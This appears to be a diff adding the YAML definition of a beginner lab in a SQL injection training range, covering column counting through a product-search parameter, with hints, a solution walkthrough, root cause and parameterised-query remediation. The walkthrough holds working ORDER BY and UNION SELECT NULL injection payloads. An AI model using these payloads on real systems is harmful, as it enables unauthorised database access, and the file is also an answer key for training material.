@@ -1,0 +1,73 @@
+# UNI-01 — Determine the number of columns
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: UNI-01
+order: 6
+title: Determine the number of columns
+category: union
+difficulty: Beginner
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: Find how many columns the product search returns.
+scenario: The site search concatenates the search term into a LIKE pattern and renders each returned row as a product
+  card.
+objective: Make the search return an additional row in which every column is NULL.
+application:
+  feature: search.products
+  feature_name: Site-wide product search
+  route: GET /search
+  parameter: q (query string)
+  query_context: String literal inside LIKE '%…%'
+  verbose_errors: false
+completion:
+  validator: null_row
+  condition: The search query's result set contained a row made only of NULL values.
+  evidence: The search query's result set is checked for a row made only of NULL values.
+prerequisites:
+- None.
+learning_objectives:
+- Find the column count with ORDER BY n or UNION SELECT NULL,…
+- Understand why NULL is the safest UNION placeholder.
+accounts: []
+hints:
+- A UNION only works when both SELECTs return the same number of columns.
+- Add <code>NULL</code> values one at a time until the error disappears.
+- <code>ORDER BY 1</code>, <code>ORDER BY 2</code>, … fails once you pass the last column.
+solution:
+  walkthrough:
+  - text: 'Search for anything. The query is roughly:'
+    code: |-
+      SELECT p.id, p.name, p.brand, p.price FROM products p
+      WHERE p.is_released = 1 AND CONCAT(p.name, ' ', p.brand) LIKE '%<q>%'
+      ORDER BY p.rating_count DESC LIMIT 48
+  - text: 'Count columns with ORDER BY: <code>ORDER BY 4</code> works, <code>ORDER BY 5</code> errors.'
+    code: /search?q='+ORDER+BY+5--+-
+  - text: 'Now append a row of NULLs:'
+    code: /search?q='+UNION+SELECT+NULL,NULL,NULL,NULL--+-
+  - text: An extra empty product card appears at the end of the results. Solved.
+source_to_sink:
+- 'Source: q (query string) — sent to GET /search.'
+- 'Feature: Site-wide product search.'
+- While this lab runs in vulnerable mode the shop dispatches to search(); otherwise the parameterised search() runs.
+- 'Sink: the value is concatenated into the SQL text (String literal inside LIKE ''%…%'') and executed by Database.raw()
+  on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: The search query''s result set contained a row made only of NULL values.'
+root_cause: The application builds its SQL statement by inserting q directly into the query text, so quotes, comments
+  and keywords in the input change the statement's structure instead of being treated as data.
+remediation: 'Keep the SQL text fixed and pass every value as a driver parameter (%s placeholders), as search()
+  does. Defence in depth: a least-privilege database account per application, statement timeouts and generic error
+  pages.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template,
+    creates a new least-privilege account and writes newly randomised secrets. The instance's generation number
+    goes up, so any shop session still bound to the old instance is signed out. Your progress record (solved before,
+    hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-UNI-01
+  vulnerable: nexamart.storefront.vulnerable.catalog.search
+  secure: nexamart.storefront.repositories.catalog.search
+regression_test: tests/test_labs.py::x_uni01
